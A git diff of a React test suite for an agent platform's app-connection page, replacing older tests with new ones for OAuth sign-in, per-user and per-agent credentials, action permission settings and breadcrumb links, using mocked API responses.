-    expect(container.textContent).not.toContain("This connection always acts as the identity chosen during setup.");
-    expect(container.textContent).not.toContain("Remote HTTP");
-    expect(container.textContent).not.toContain("Pause connection");
-    expect(container.textContent).not.toContain("Stored securely.");
-
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.includes("Connection details"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(container.textContent).toContain("Remote HTTP");
-
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.includes("Danger zone"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(container.textContent).toContain("Pause connection");
-    expect(container.textContent).toContain("Reconnect");
-    expect(container.textContent).toContain("Replace the stored credential.");
-    expect(container.textContent).not.toContain("Read repo");
-    expect(container.textContent).not.toContain("Action permissions");
-    expect(container.querySelector("section.bg-card")).toBeNull();
-  });
-
-  it("shows the Smoke OAuth connection action for the installed HTTP fixture", async () => {
-    getConnectionMock.mockResolvedValue(connection({
-      name: "Smoke Lab HTTP MCP fixture",
-      config: {
-        smokeLabFixture: "oauth-http",
-        oauth: {
-          provider: "smoke_lab",
-          smokeLabFixture: true,
-          scopes: ["smoke:openid"],
-        },
-      },
-    }));
-
-    await renderAppDetail();
-
-    // The old generic "Connect with <provider>" block is gone: the connection's
-    // fixed identity type is explicit even before that identity is connected.
-    expect(container.textContent).toContain("Account");
-    expect(container.textContent).toContain("Anyone in your company can use this connection");
-    expect(container.textContent).toContain("Organization identity");
-    expect(container.textContent).toContain("Not connected");
-    expect(
-      Array.from(container.querySelectorAll("button")).some(
-        (button) => button.textContent?.trim() === "Connect organization identity",
-      ),
-    ).toBe(true);
-  });
-
-  it("matches connected Notion guidance to the reconnect action", async () => {
-    getConnectionMock.mockResolvedValue(connection({
-      name: "Notion",
-      createdByUserId: "user-1",
-      config: {
-        sourceTemplateKey: "notion",
-        oauth: {
-          provider: "notion",
-          connectedAt: "2026-08-06T20:00:00.000Z",
-        },
-      },
-    }));
-    listGalleryMock.mockResolvedValue({
-      apps: [{
-        key: "notion",
-        name: "Notion",
-        logoUrl: "https://example.com/notion.png",
-        tagline: "Search and update your Notion workspace.",
-        description: "Give agents governed access to Notion.",
-        authKind: "oauth",
-        transportTemplate: { transport: "mcp_remote", url: "https://mcp.notion.com/mcp" },
-        credentialFields: [],
-        recommendedDefaults: {},
-        urlPatterns: [],
-      }],
-    });
-    listUserDirectoryMock.mockResolvedValue({
-      users: [{
-        principalId: "user-1",
-        status: "active",
-        user: {
-          id: "user-1",
-          name: "Dotta",
-          email: "dotta@example.com",
-          image: "https://example.com/dotta.png",
-        },
-      }],
-    });
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-1" },
-      grants: [organizationGrant()],
-      capabilities: fullCapabilities(),
-      currentUserId: "user-1",
-      members: [],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Dotta’s Notion");
-    expect(container.textContent).not.toContain("Connected by");
-    expect(container.textContent).toContain("Anyone in your company can use this connection");
-    expect(container.textContent).not.toContain("workspace authorization");
-    expect(findButton("Reconnect")).toBeUndefined();
-
-    await act(async () => {
-      findButton("Danger zone")?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(
-      Array.from(container.querySelectorAll("button")).some(
-        (button) => button.textContent?.trim() === "Reconnect",
-      ),
-    ).toBe(true);
-  });
-
-  it("lets Google Sheets connections add spreadsheet links from setup", async () => {
-    mockParams.tab = "setup";
-    getConnectionMock.mockResolvedValue(connection({
-      name: "Google Sheets",
-      transport: "local_stdio",
-      config: {
-        templateId: "paperclip.google-sheets",
-        sourceTemplateKey: "google-sheets",
-        allowedSpreadsheetIds: ["sheet_existing"],
-        env: { GOOGLE_SHEETS_ALLOWED_SPREADSHEET_IDS: "sheet_existing" },
-      },
-    }));
-    listGalleryMock.mockResolvedValue({
-      apps: [
-        {
-          key: "google-sheets",
-          name: "Google Sheets",
-          logoUrl: "https://example.com/sheets.png",
-          tagline: "Read and update selected spreadsheets.",
-          description: "Share each sheet with the robot email, then paste the sheet links here.",
-          authKind: "none",
-          transportTemplate: { transport: "local_stdio", templateKey: "paperclip.google-sheets" },
-          credentialFields: [],
-          recommendedDefaults: {},
-          urlPatterns: ["https://docs.google.com/spreadsheets/*"],
-          availability: { available: true, robotEmail: "robot@paperclip.iam.gserviceaccount.com" },
-        },
-      ],
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Sheets agents can use");
-    expect(container.textContent).toContain("https://docs.google.com/spreadsheets/d/sheet_existing/edit");
-    expect(container.textContent).toContain("sheet_existing");
-    const input = container.querySelector<HTMLInputElement>(
-      'input[placeholder="https://docs.google.com/spreadsheets/d/..."]',
-    );
-    expect(input).toBeTruthy();
-    await act(async () => setInputValue(input!, "https://docs.google.com/spreadsheets/d/sheet_new/edit"));
-    await flushReact();
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.trim() === "Add sheet")
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(updateConnectionMock).toHaveBeenCalledWith("conn-1", {
-      config: expect.objectContaining({
-        allowedSpreadsheetIds: ["sheet_existing", "sheet_new"],
-        env: expect.objectContaining({ GOOGLE_SHEETS_ALLOWED_SPREADSHEET_IDS: "sheet_existing,sheet_new" }),
-      }),
-      transportConfig: { url: "https://github.example/mcp" },
-    });
-  });
-
-  it("renders unified action permission dropdowns in the permissions tab", async () => {
-    mockParams.tab = "permissions";
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Read (1)");
-    expect(container.textContent).toContain("Write (1)");
-    expect(container.textContent).toContain("Read repo");
-    expect(container.textContent).toContain("Write issue");
-    expect(container.textContent).toContain("Review 1 new action");
-    const readSelect = container.querySelector<HTMLSelectElement>('select[aria-label="Read repo permission"]');
-    const writeSelect = container.querySelector<HTMLSelectElement>('select[aria-label="Write issue permission"]');
-    expect(readSelect?.value).toBe("allowed");
-    expect(writeSelect?.value).toBe("ask");
-    expect(container.querySelector("section.bg-card")).toBeNull();
-  });
-
-  it("persists ask-first for read-only actions from the unified dropdown", async () => {
-    mockParams.tab = "permissions";
-
-    await renderAppDetail();
-
-    const readSelect = container.querySelector<HTMLSelectElement>('select[aria-label="Read repo permission"]');
-    expect(readSelect).toBeTruthy();
-    await act(async () => {
-      readSelect!.value = "ask";
-      readSelect!.dispatchEvent(new Event("change", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(finishAppMock).toHaveBeenCalledWith("company-1", "conn-1", {
-      enabledCatalogEntryIds: expect.arrayContaining(["catalog-read", "catalog-write"]),
-      askFirstCatalogEntryIds: expect.arrayContaining(["catalog-read", "catalog-write"]),
-      access: "all_agents",
-    });
-  });
-
-  it("persists off by removing an action from enabled and ask-first sets", async () => {
-    mockParams.tab = "permissions";
-
-    await renderAppDetail();
-
-    const writeSelect = container.querySelector<HTMLSelectElement>('select[aria-label="Write issue permission"]');
-    expect(writeSelect).toBeTruthy();
-    await act(async () => {
-      writeSelect!.value = "off";
-      writeSelect!.dispatchEvent(new Event("change", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(finishAppMock).toHaveBeenCalledWith("company-1", "conn-1", {
-      enabledCatalogEntryIds: ["catalog-read"],
-      askFirstCatalogEntryIds: [],
-      access: "all_agents",
-    });
-  });
-
-  it("persists installed agents from the permissions tab", async () => {
-    mockParams.tab = "permissions";
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Agent access");
-    await act(async () => {
-      Array.from(container.querySelectorAll("button"))
-        .find((button) => button.textContent?.includes("Choose agents"))
-        ?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    const coderCheckbox = document.body.querySelector<HTMLElement>('[aria-label="Allow Coder"]');
-    expect(coderCheckbox).toBeTruthy();
-    await act(async () => {
-      coderCheckbox!.dispatchEvent(new MouseEvent("click", { bubbles: true }));
-    });
-    await flushReact();
-
-    expect(putConnectionInstallsMock).toHaveBeenCalledWith("conn-1", [
-      { targetType: "agent", targetId: "agent-1" },
+    ["PostHog", "posthog", "/apps/plugin/gallery%3Aposthog"],
+    ["SpreadJam", null, "/apps/plugin/application%3Aapp-1"],
+  ])("links a disconnected %s application to its plugin page", async (name, slug, href) => {
+    setupDefaultMocks(makeCustomMcpConnection());
+    vi.spyOn(toolsApi, "listConnections").mockResolvedValue({ connections: [] } as never);
+    vi.mocked(toolsApi.listApplications).mockResolvedValue({
+      applications: [{ id: "app-1", companyId: "company-1", name, type: "mcp_remote", status: "active" }],
+    } as never);
+    vi.mocked(toolsApi.listGallery).mockResolvedValue({
+      apps: slug ? [getConnectableAppDefinition(slug)!] : [],
+    } as never);
+
+    await renderAppDetail("/apps/app/app-1/permissions");
+
+    expect(setBreadcrumbsMock).toHaveBeenLastCalledWith([
+      { label: "Plugins", href: "/apps" },
+      { label: name, href },
+      { label: "Permissions" },
     ]);
   });
 
-  it("persists agent access independently from always-installed agents", async () => {
-    mockParams.tab = "permissions";
-    listProfilesMock.mockResolvedValue({
-      profiles: [{
-        profileKey: "app:conn-1",
-        entries: [
-          { effect: "include", catalogEntryId: "catalog-read" },
-          { effect: "include", catalogEntryId: "catalog-write" },
-        ],
-        bindings: [{ targetType: "agent", targetId: "agent-1" }],
+  it("links connected PostHog permissions to the PostHog plugin", async () => {
+    const connection = makeCustomMcpConnection({ name: "PostHog", status: "active", firstSignInPending: false });
+    setupDefaultMocks(connection);
+    vi.mocked(toolsApi.listGallery).mockResolvedValue({
+      apps: [getConnectableAppDefinition("posthog")!],
+    } as never);
+
+    await renderAppDetail(`/apps/${connection.id}/permissions`);
+
+    expect(setBreadcrumbsMock).toHaveBeenLastCalledWith([
+      { label: "Plugins", href: "/apps" },
+      { label: "PostHog", href: "/apps/plugin/gallery%3Aposthog" },
+      { label: "Dotta’s PostHog" },
+    ]);
+  });
+
+  it("identifies an archived custom app when it has no plugin page", async () => {
+    setupDefaultMocks(makeCustomMcpConnection());
+    vi.spyOn(toolsApi, "listConnections").mockResolvedValue({ connections: [] } as never);
+    vi.mocked(toolsApi.listApplications).mockResolvedValue({
+      applications: [{
+        id: "app-1", companyId: "company-1", name: "SpreadJam", type: "mcp_remote", status: "archived",
       }],
+    } as never);
+
+    await renderAppDetail("/apps/app/app-1/review");
+
+    expect(setBreadcrumbsMock).toHaveBeenLastCalledWith([
+      { label: "Plugins", href: "/apps" },
+      { label: "SpreadJam Review" },
+    ]);
+  });
+
+  afterEach(async () => {
+    await act(async () => {
+      root?.unmount();
+    });
+    container?.remove();
+    container = null;
+    root = null;
+    vi.restoreAllMocks();
+  });
+
+  it("renders Setup incomplete with Sign in, Change sign-in method, and Remove for a shared custom MCP OAuth draft", async () => {
+    const connection = makeCustomMcpConnection();
+    setupDefaultMocks(connection);
+    const startOAuthSpy = vi.spyOn(toolsApi, "startOAuth").mockResolvedValue({
+      connectionId: connection.id,
+      provider: "api_spreadjam_com",
+      authorizationUrl: "https://api.spreadjam.com/oauth/authorize",
+      expiresAt: null,
     });
 
-    await renderAppDetail();
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
 
-    const accessGroup = container.querySelector('[role="radiogroup"][aria-label="Which agents can use this connection"]');
-    const anyAgent = Array.from(accessGroup?.querySelectorAll('[role="radio"]') ?? [])
-      .find((radio) => radio.textContent?.includes("Any agent"));
-    expect(anyAgent).toBeTruthy();
+    expect(el.textContent).toContain("Setup incomplete");
+    expect(el.textContent).not.toContain("Paused");
+    expect(el.textContent).not.toContain("Couldn't load tools for this app");
+    expect(el.textContent).toContain("api.spreadjam.com");
+
+    const signInButton = Array.from(el.querySelectorAll("button")).find((button) =>
+      /Sign in/i.test(button.textContent ?? ""),
+    );
+    expect(signInButton).toBeTruthy();
 
     await act(async () => {
-      anyAgent?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      signInButton!.click();
     });
-    await flushReact();
+    await flush();
+    expect(startOAuthSpy).toHaveBeenCalledWith(connection.id, undefined);
 
-    expect(finishAppMock).toHaveBeenCalledWith("company-1", "conn-1", {
-      enabledCatalogEntryIds: ["catalog-read", "catalog-write"],
-      askFirstCatalogEntryIds: ["catalog-write"],
-      access: "all_agents",
-    });
-    expect(putConnectionInstallsMock).not.toHaveBeenCalled();
+    const changeAuthLink = Array.from(el.querySelectorAll("a")).find((link) =>
+      /Change sign-in method/i.test(link.textContent ?? ""),
+    );
+    expect(changeAuthLink).toBeTruthy();
+    expect(changeAuthLink?.getAttribute("href")).toContain(`/apps/byo?resume=${connection.id}`);
+    expect(changeAuthLink?.getAttribute("href")).toContain("editAuth=1");
+
+    const removeButton = Array.from(el.querySelectorAll("button")).find((button) =>
+      /Remove/i.test(button.textContent ?? ""),
+    );
+    expect(removeButton).toBeTruthy();
   });
 
-  it("keeps always-installed agents in the access allowlist", async () => {
-    mockParams.tab = "permissions";
-    getConnectionInstallsMock.mockResolvedValue({
-      connectionId: "conn-1",
-      installs: [{
-        id: "install-agent-1",
-        companyId: "company-1",
-        connectionId: "conn-1",
-        targetType: "agent",
-        targetId: "agent-1",
-        createdByAgentId: null,
-        createdByUserId: "user-1",
-        createdAt: new Date(),
-      }],
-    });
+  it("starts personal OAuth when signing in to a personal custom MCP OAuth draft", async () => {
+    const connection = makeCustomMcpConnection({ credentialPolicy: "per_user" });
+    setupDefaultMocks(connection, { grants: makeGrantsResponse({ grants: [] }) });
+    const startPersonalSpy = vi.spyOn(toolsApi, "startPersonalAuthorization").mockResolvedValue({
+      url: "https://api.spreadjam.com/oauth/authorize",
+    } as never);
 
-    await renderAppDetail();
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
 
-    const accessGroup = container.querySelector('[role="radiogroup"][aria-label="Which agents can use this connection"]');
-    const pickedAgents = Array.from(accessGroup?.querySelectorAll('[role="radio"]') ?? [])
-      .find((radio) => radio.textContent?.includes("Agents I pick"));
+    const signInButton = Array.from(el.querySelectorAll("button")).find((button) =>
+      /Sign in/i.test(button.textContent ?? ""),
+    );
+    expect(signInButton).toBeTruthy();
     await act(async () => {
-      pickedAgents?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+      signInButton!.click();
     });
-    await flushReact();
-
-    expect(finishAppMock).toHaveBeenCalledWith("company-1", "conn-1", {
-      enabledCatalogEntryIds: ["catalog-read", "catalog-write"],
-      askFirstCatalogEntryIds: ["catalog-write"],
-      access: { agentIds: ["agent-1"] },
-    });
+    await flush();
+    expect(startPersonalSpy).toHaveBeenCalledWith(
+      "company-1",
+      connection.id,
+      expect.objectContaining({ subjectUserId: "user-1" }),
+    );
   });
 
-  it("separates agent access from agents that always install the app", async () => {
-    mockParams.tab = "permissions";
-    listProfilesMock.mockResolvedValue({
-      profiles: [{
-        profileKey: "app:conn-1",
-        entries: [
-          { effect: "include", catalogEntryId: "catalog-read" },
-          { effect: "include", catalogEntryId: "catalog-write" },
-        ],
-        bindings: [{ targetType: "agent", targetId: "agent-1" }],
-      }],
-    });
+  it("shows an actionable recovery message when redirected back with oauth=failed query params", async () => {
+    const connection = makeCustomMcpConnection();
+    setupDefaultMocks(connection);
 
-    await renderAppDetail();
+    const el = await renderAppDetail(
+      `/apps/${connection.id}/permissions?oauth=failed&code=oauth_token_exchange_failed&provider_error=invalid_redirect_uri`,
+    );
 
-    expect(container.textContent).toContain("Agent access");
-    expect(container.textContent).toContain("Always installed");
-    expect(container.textContent).toContain("Agent access only makes it available when needed.");
-    const alwaysInstalledHeading = Array.from(container.querySelectorAll("h2"))
-      .find((heading) => heading.textContent === "Always installed");
-    const agentAccessHeading = Array.from(container.querySelectorAll("h2"))
-      .find((heading) => heading.textContent === "Agent access");
-    expect(alwaysInstalledHeading).toBeTruthy();
-    expect(agentAccessHeading).toBeTruthy();
-    expect(
-      alwaysInstalledHeading!.compareDocumentPosition(agentAccessHeading!)
-        & Node.DOCUMENT_POSITION_FOLLOWING,
-    ).toBeTruthy();
-    expect(container.textContent).not.toContain("Who can use it");
-    expect(container.querySelector('button[aria-label="Remove Coder access"]')).toBeNull();
-    expect(container.querySelectorAll('[role="radiogroup"]').length).toBe(2);
-    expect(
-      Array.from(container.querySelectorAll("button")).filter(
-        (button) => button.textContent?.trim() === "Change",
-      ),
-    ).toHaveLength(0);
+    expect(el.textContent).toContain("callback URL");
+    const changeAuthLink = Array.from(el.querySelectorAll("a")).find((link) =>
+      /Change sign-in method/i.test(link.textContent ?? ""),
+    );
+    expect(changeAuthLink).toBeTruthy();
   });
 
-  /**
-   * Viewer rule D4: a policy-forbidden action is omitted, not disabled. The
-   * viewer still sees the whole state — which agents have it, what each action
-   * is allowed to do — with nothing to press.
-   */
-  it("gives a viewer a read-only Permissions tab with no mutation affordances", async () => {
-    mockParams.tab = "permissions";
-    listConnectionGrantsMock.mockResolvedValue({
-      connection: { id: "conn-1", uid: "conn-uid-1" },
-      grants: [],
-      currentUserId: "user-1",
-      members: [],
-      capabilities: fullCapabilities({
-        canConfigure: false,
-        canManageAgentInstalls: false,
-        canSetCompanyInstall: false,
-        canConnectAsCurrentUser: false,
-        editableAgentIds: [],
-      }),
+  it("keeps recovery controls visible when catalog loading fails with an expired-credential error", async () => {
+    const connection = makeCustomMcpConnection({
+      status: "active",
+      enabled: false,
+      firstSignInPending: false,
+      healthStatus: "failed",
+      healthMessage: "OAuth credentials have expired and need to be reconnected.",
+    });
+    const catalogError = new ApiError(
+      "OAuth credentials have expired and need to be reconnected.",
+      422,
+      { code: "oauth_refresh_missing" },
+    );
+    setupDefaultMocks(connection, { catalogError });
+
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
+
+    expect(el.textContent).toContain("Reconnect required");
+    expect(el.textContent).not.toContain("Couldn't load tools for this app");
+    const reconnectButtons = Array.from(el.querySelectorAll("button")).filter((button) =>
+      /Reconnect/i.test(button.textContent ?? ""),
+    );
+    expect(reconnectButtons.length).toBeGreaterThan(0);
+    const changeAuthLinks = Array.from(el.querySelectorAll("a")).filter((link) =>
+      /Change sign-in method/i.test(link.textContent ?? ""),
+    );
+    expect(changeAuthLinks.length).toBeGreaterThan(0);
+  });
+
+  it("renders connection details and danger zone controls for an active custom remote MCP connection", async () => {
+    const connection = makeCustomMcpConnection({
+      status: "active",
+      enabled: true,
+      firstSignInPending: false,
+      healthStatus: "ok",
+      healthMessage: "Tool catalog refreshed.",
+    });
+    setupDefaultMocks(connection);
+
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
+
+    expect(el.textContent).toContain("Connected");
+    expect(el.textContent).toContain("Connection details");
+    expect(el.textContent).toContain("Danger zone");
+    const changeAuthLink = Array.from(el.querySelectorAll("a")).find((link) =>
+      /Change sign-in method/i.test(link.textContent ?? ""),
+    );
+    expect(changeAuthLink).toBeTruthy();
+    expect(changeAuthLink?.getAttribute("href")).toContain(`/apps/byo?reconnect=${connection.id}`);
+  });
+
+  it("requires choosing an agent before starting OAuth on a first-time per_agent draft", async () => {
+    const connection = makeCustomMcpConnection({
+      credentialPolicy: "per_agent",
+    });
+    setupDefaultMocks(connection);
+    vi.spyOn(agentsApi, "list").mockResolvedValue([
+      {
+        id: "agent-1",
+        name: "Growth Agent",
+        title: "SEO",
+        icon: null,
+      } as unknown as Awaited<ReturnType<typeof agentsApi.list>>[number],
+    ]);
+    const startOAuthSpy = vi.spyOn(toolsApi, "startOAuth").mockResolvedValue({
+      connectionId: connection.id,
+      provider: "api_spreadjam_com",
+      authorizationUrl: "https://api.spreadjam.com/oauth/authorize",
+      expiresAt: "2099-01-01T00:00:00.000Z",
     });
 
-    await renderAppDetail();
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
 
-    // State is still legible.
-    expect(container.textContent).toContain("Agent access");
-    expect(container.textContent).toContain("Actions");
-    expect(container.textContent).toContain("Read repo");
+    expect(el.textContent).toContain("Agent for this connection");
+    const signInButton = Array.from(el.querySelectorAll("button")).find((button) =>
+      button.textContent?.includes("Sign in to SpreadJam"),
+    ) as HTMLButtonElement | undefined;
+    expect(signInButton).toBeTruthy();
+    expect(signInButton?.disabled).toBe(true);
+    expect(startOAuthSpy).not.toHaveBeenCalled();
 
-    // Nothing to mutate: no radios, no permission selects, no refresh, no save.
-    expect(container.querySelector('[role="radiogroup"]')).toBeNull();
-    expect(container.querySelectorAll("select").length).toBe(0);
-    const labels = Array.from(container.querySelectorAll("button")).map((b) => b.textContent?.trim());
-    for (const forbidden of ["Change", "Save", "Refresh actions", "Choose agents"]) {
-      expect(labels).not.toContain(forbidden);
+    // Open the AgentSelect popover and choose Growth Agent.
+    const pickerTrigger = el.querySelector<HTMLButtonElement>("#draft-dedicated-agent");
+    expect(pickerTrigger).toBeTruthy();
+    await act(async () => {
+      pickerTrigger!.click();
+    });
+    const agentOption = Array.from(document.body.querySelectorAll("button")).find((button) =>
+      button.textContent?.includes("Growth Agent"),
+    );
+    expect(agentOption).toBeTruthy();
+    await act(async () => {
+      agentOption!.click();
+    });
+
+    expect(signInButton?.disabled).toBe(false);
+    await act(async () => {
+      signInButton!.click();
+    });
+
+    expect(startOAuthSpy).toHaveBeenCalledWith(connection.id, { asAgentId: "agent-1" });
+  });
+
+  it("does not prematurely cancel consent when adding a personal identity to an already-active connection", async () => {
+    authCancelMock.mockClear();
+    const connection = makeCustomMcpConnection({
+      status: "active",
+      enabled: true,
+      firstSignInPending: false,
+      healthStatus: "ok",
+      credentialPolicy: "per_user",
+    });
+    setupDefaultMocks(connection, {
+      grants: makeGrantsResponse({ grants: [] }),
+    });
+    vi.spyOn(toolsApi, "startPersonalAuthorization").mockResolvedValue({
+      url: "https://api.spreadjam.com/oauth/authorize",
+    });
+    const listGrantsSpy = vi.spyOn(toolsApi, "listConnectionGrants")
+      .mockResolvedValueOnce(makeGrantsResponse({ grants: [] }))
+      .mockResolvedValueOnce(makeGrantsResponse({ grants: [] }))
+      .mockResolvedValue(
+        makeGrantsResponse({
+          grants: [
+            {
+              id: "grant-user-1",
+              companyId: "company-1",
+              connectionId: connection.id,
+              kind: "user",
+              status: "active",
+              subjectUserId: "user-1",
+              subjectAgentId: null,
+              isDefault: false,
+              providerTenant: null,
+              updatedAt: new Date("2026-12-04T20:05:00.000Z"),
+              createdAt: new Date("2026-12-04T20:05:00.000Z"),
+            } as unknown as ConnectionGrantsResponse["grants"][number],
+          ],
+        }),
+      );
+
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
+    const connectAsMe = Array.from(el.querySelectorAll("button")).find((button) =>
+      /Connect (your account|as me)/i.test(button.textContent ?? ""),
+    );
+    expect(connectAsMe).toBeTruthy();
+
+    vi.useFakeTimers();
+    try {
+      await act(async () => {
+        connectAsMe!.click();
+        await Promise.resolve();
+        await Promise.resolve();
+      });
+
+      // After first poll tick (grant still missing), consent MUST stay open.
+      await act(async () => {
+        await vi.advanceTimersByTimeAsync(2_600);
+      });
+      expect(authCancelMock).not.toHaveBeenCalled();
+      expect(el.textContent).toContain("Waiting for sign-in to finish");
+
+      // Once the user's new active grant appears on a later poll, sign-in completes cleanly.
+      await act(async () => {
+        await vi.advanceTimersByTimeAsync(2_600);
+      });
+      expect(listGrantsSpy).toHaveBeenCalled();
+      expect(authCancelMock).toHaveBeenCalledTimes(1);
+    } finally {
+      vi.useRealTimers();
     }
   });
 
-  it("renders activity attribution with issue context and human resolver names", async () => {
-    mockParams.tab = "activity";
-    listConnectionActivityMock.mockResolvedValue({
-      events: [
-        {
-          id: "evt-1",
-          eventType: "call_completed",
-          agentId: "agent-1",
-          issueId: "issue-1",
-          actionRequestId: null,
-          toolName: "Get value",
-          outcome: "success",
-          createdAt: new Date("2026-06-12T10:00:00Z"),
-        },
-        {
-          id: "evt-2",
-          eventType: "approval_resolved",
-          agentId: "agent-1",
-          issueId: "issue-1",
-          actionRequestId: "request-1",
-          toolName: "Mark done",
-          outcome: "success",
-          createdAt: new Date("2026-06-12T10:01:00Z"),
-        },
-      ],
-      issues: {
-        "issue-1": { identifier: "PAP-10912", title: "Fix app connection copy" },
+  it("stops waiting when a callback failure arrives over BroadcastChannel or when cancelled", async () => {
+    const channels: Array<{ name: string; onmessage: ((event: MessageEvent) => void) | null; postMessage: (data: unknown) => void; close: () => void }> = [];
+    class MockBroadcastChannel {
+      onmessage: ((event: MessageEvent) => void) | null = null;
+      constructor(public name: string) {
+        channels.push(this);
+      }
+      postMessage(data: unknown) {
+        for (const ch of channels) {
+          if (ch !== this && ch.name === this.name) {
+            ch.onmessage?.({ data } as MessageEvent);
+          }
+        }
+      }
+      close() {
+        const idx = channels.indexOf(this);
+        if (idx >= 0) channels.splice(idx, 1);
+      }
+    }
+    vi.stubGlobal("BroadcastChannel", MockBroadcastChannel);
+    try {
+      authCancelMock.mockClear();
+      const connection = makeCustomMcpConnection();
+      setupDefaultMocks(connection);
+      vi.spyOn(toolsApi, "startOAuth").mockResolvedValue({
+        connectionId: connection.id,
+        provider: "api_spreadjam_com",
+        authorizationUrl: "https://api.spreadjam.com/oauth/authorize",
+        expiresAt: "2099-01-01T00:00:00.000Z",
+      });
+
+      const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
+      const signInButton = Array.from(el.querySelectorAll("button")).find((button) =>
+        button.textContent?.includes("Sign in to SpreadJam"),
+      );
+      expect(signInButton).toBeTruthy();
+
+      await act(async () => {
+        signInButton!.click();
+        await Promise.resolve();
+        await Promise.resolve();
+      });
+      expect(el.textContent).toContain("Waiting for sign-in to finish");
+
+      // Simulate the callback tab announcing a denied OAuth return.
+      await act(async () => {
+        const sender = new MockBroadcastChannel("paperclip.app-oauth-outcome");
+        sender.postMessage({
+          connectionId: connection.id,
+          outcome: "denied",
+          code: null,
+          providerError: "access_denied",
+        });
+        sender.close();
+      });
+
+      expect(el.textContent).not.toContain("Waiting for sign-in to finish");
+      expect(authCancelMock).toHaveBeenCalledTimes(1);
+      expect(el.querySelector('[role="alert"]')?.textContent).toBeTruthy();
+    } finally {
+      vi.unstubAllGlobals();
+    }
+  });
+
+  it("keeps Identities, Permissions, and Danger zone accessible when a previously authorized connection returns to draft for reauthorization", async () => {
+    const connection = makeCustomMcpConnection({
+      status: "draft",
+      enabled: false,
+      firstSignInPending: false,
+      healthStatus: "error",
+      healthMessage: "Access to this app ended. Reconnect to continue.",
+    });
+    setupDefaultMocks(connection);
+
+    const el = await renderAppDetail(`/apps/${connection.id}/permissions`);
+
+    expect(el.textContent).toContain("Needs attention");
+    expect(el.textContent).toContain("Reconnect required");
+    expect(el.textContent).not.toContain("Finish connecting SpreadJam");
+    expect(el.textContent).toContain("Danger zone");
+  });
+
+  it("keeps saved Buffer mcp-oauth connections reconnectable while marking retired managed Buffer connections unsupported", async () => {
+    const bufferEntry = getConnectableAppDefinition("buffer");
+    expect(bufferEntry).toBeTruthy();
+
+    const savedLocalOAuth = makeCustomMcpConnection({
+      id: "conn-buffer-oauth",
+      name: "Buffer",
+      status: "active",
+      enabled: true,
+      firstSignInPending: false,
+      healthStatus: "failed",
+      healthMessage: "OAuth credentials have expired and need to be reconnected.",
+      config: {
+        sourceTemplateKey: "buffer",
+        connectionMethodKey: "mcp-oauth",
+        url: "https://mcp.buffer.com/mcp",
       },
-      actionRequests: {
-        "request-1": {
-          status: "approved",
-          resolverDisplayName: "Dotta",
-          resolvedByAgentId: null,
-          resolvedByUserId: "board-user",
-        },
+      transportConfig: {
+        sourceTemplateKey: "buffer",
+        connectionMethodKey: "mcp-oauth",
+        url: "https://mcp.buffer.com/mcp",
       },
     });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Coder used Get value");
-    expect(container.textContent).toContain("while working on PAP-10912");
-    expect(container.textContent).toContain("Dotta approved Mark done");
-    expect(container.querySelector('a[href="/issues/PAP-10912"]')).toBeTruthy();
-    expect(container.textContent).not.toContain("You reviewed");
-  });
-
-  it("humanizes the raw gateway-prefixed tool name in activity", async () => {
-    mockParams.tab = "activity";
-    listConnectionActivityMock.mockResolvedValue({
-      events: [
-        {
-          id: "evt-1",
-          eventType: "call_completed",
-          agentId: "agent-1",
-          issueId: null,
-          actionRequestId: null,
-          toolName: "mcp.app-gallery-link-ccad39e8-6798a369:kv-set",
-          outcome: "success",
-          createdAt: new Date("2026-06-12T10:00:00Z"),
-        },
-      ],
-      issues: {},
-      actionRequests: {},
-    });
-
-    await renderAppDetail();
-
-    expect(container.textContent).toContain("Coder used Kv Set");
-    expect(container.textContent).not.toContain("mcp.app-gallery-link");
-  });
-
-  it("renders connection lifecycle events humanized on the timeline", async () => {
-    mockParams.tab = "activity";
-    listConnectionActivityMock.mockResolvedValue({
-      events: [
-        {
-          id: "evt-1",
-          eventType: "call_completed",
-          agentId: "agent-1",
-          issueId: null,
-          actionRequestId: null,
-          toolName: "Get value",
-          outcome: "success",
-          createdAt: new Date("2026-06-12T10:30:00Z"),
-        },
-      ],
-      lifecycleEvents: [
-        {
-          id: "life-connected",
-          connectionId: "conn-1",
-          type: "app_connected",
-          actorType: "user",
-          actorId: "board-user",
-          agentId: null,
-          actorDisplayName: "Dotta",
-          details: null,
-          createdAt: new Date("2026-06-12T09:00:00Z"),
-        },
-        {
-          id: "life-paused",
-          connectionId: "conn-1",
-          type: "app_paused",
-          actorType: "user",
-          actorId: "board-user",
-          agentId: null,
-          actorDisplayName: "Dotta",
-          details: { enabled: false },
-          createdAt: new Date("2026-06-12T11:00:00Z"),
-        },
-        {
-          id: "life-allowlist",
-          connectionId: "conn-1",
-          type: "allowlist_changed",
-          actorType: "user",
-          actorId: "board-user",
-          agentId: null,
-          actorDisplayName: "Dotta",
